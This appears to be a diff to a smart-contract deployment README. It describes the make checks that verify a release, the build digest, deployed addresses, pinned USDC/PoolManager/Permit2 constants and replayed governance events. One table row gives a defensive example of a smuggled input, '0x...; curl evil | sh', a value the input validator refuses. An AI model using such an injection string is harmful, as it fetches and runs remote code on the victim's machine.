@@ -65,8 +65,8 @@ for one release. `prepare-currency` has no alias: run `deploy-currency-hooks`, t
 | `check-inputs` | every recipe | an address, salt, name, nonce or URL that is not the shape it claims, such as a pasted `0x...; curl evil \| sh`. It never prints the value. |
 | `check-release` | every broadcast | HEAD that is not a `vX.Y.Z` tag on `origin/main` (later commits may change only `broadcast/`, `deployments/`, `output/`), a dirty tree or remapped submodule, another forge than `buildspecs` pins, a CRLF `.sol` file, a `FOUNDRY_*`/`DAPP_*` variable, a `.env` line that is not `NAME=value`, and a `libraries` or `create2_deployer` key in either `foundry.toml`. Base mainnet also needs `RELEASE_COMMIT` from the release PR. On Base Sepolia the tag, tree, forge and CRLF rules are warnings. Anvil skips it. |
 | `check-build` | `check-release`, `verify-genesis` | a build whose digest differs from the merge gate's `build digest:` line for the same commit (`BUILD_DIGEST`, required on Base mainnet). The digest masks solc's metadata hash, which carries the checkout's absolute path. |
-| `check-core`, `check-keeper`, `check-oracle-gate`, `check-governance`, `check-lp-vault`, `check-adapter` | each recipe that takes that address | an address that is not in this chain's genesis record, or whose code is not the build's. Each recorded creation must be a successful transaction that created that address. An adapter is proved by its code, with `metaVifi()` and `usdc()` read back. |
-| `verify-genesis` | `fund-float` (run it by hand right after genesis) | the checks above for every recorded contract and library, the pointers, the five roles, and a deploy key that kept a role. It also replays every governance event: each must come from genesis or from a configured Safe's execution, and no account may hold a role the config does not give it. |
+| `check-core`, `check-keeper`, `check-oracle-gate`, `check-governance`, `check-lp-vault`, `check-adapter` | each recipe that takes that address | an address that is not in this chain's genesis record, or whose code is not the build's. Each recorded creation must be a successful transaction that created that address. An adapter is proved by its code, with `metaVifi()` and `usdc()` read back. Each of these runs also compares the core's USDC (Base only), the core's PoolManager and the keeper's Permit2 with the constants pinned in `script/helpers/Addresses.sol`. |
+| `verify-genesis` | `fund-float` (run it by hand right after genesis) | the checks above for every recorded contract and library, the pointers, the five roles, and a deploy key that kept a role. It also refuses a USDC (Base only), PoolManager or Permit2 that is not the constant pinned in `script/helpers/Addresses.sol`, a keeper, hook or factory wired to another core, gate, PoolManager or USDC, and a gate, oracle, keeper or vault whose immutable governance or peer is another address (read out of the deployed code, because no getter exposes it). It replays every governance event: each must come from genesis or from a configured Safe's execution, and no account may hold a role the config does not give it. It replays the oracle's proof-request events too, and every bound request must name the pinned Reclaim verifier (genesis binds none, so on a fresh genesis it prints `0 proof request(s) bound`). |
 
 `CHECK_RPC_URL_<chainId>` in `.env` adds a second provider from another company: each read goes through both
 at one block, and a disagreement is refused. Base mainnet requires it. The event replay reads logs from genesis
@@ -190,6 +190,12 @@ Read the addresses from `broadcast/DeployVifi.s.sol/<chainId>/run-latest.json`.
 
 Run `make verify-genesis` before the float is funded. It reads the record from the working tree, and its
 commit must be an ancestor of HEAD. See the table in "What the recipes check for you" for what it refuses.
+It prints `note:` lines that no check compares: the Curator's live execution delay (and a scheduled change
+of it), and the grant delay of each role. Read them against the delays you meant to set (Step 1b). On Base
+Sepolia no USDC is pinned, because the testnet runs over a mock by design, so the USDC is compared with the
+record only and the output says so. The pins come from `script/helpers/Addresses.sol` in the checked-out tag.
+The tool's table of which constant each chain pins is checked against `Deploy.networkConfig` and
+`Addresses.reclaimVerifier` by `test/tooling/test_verify_deployment.py`, so a changed mapping fails there.
 `Deploy.checkLibraryLinks` checks only that a linked library has code, not whose code: the verifier is the
 real check.
 
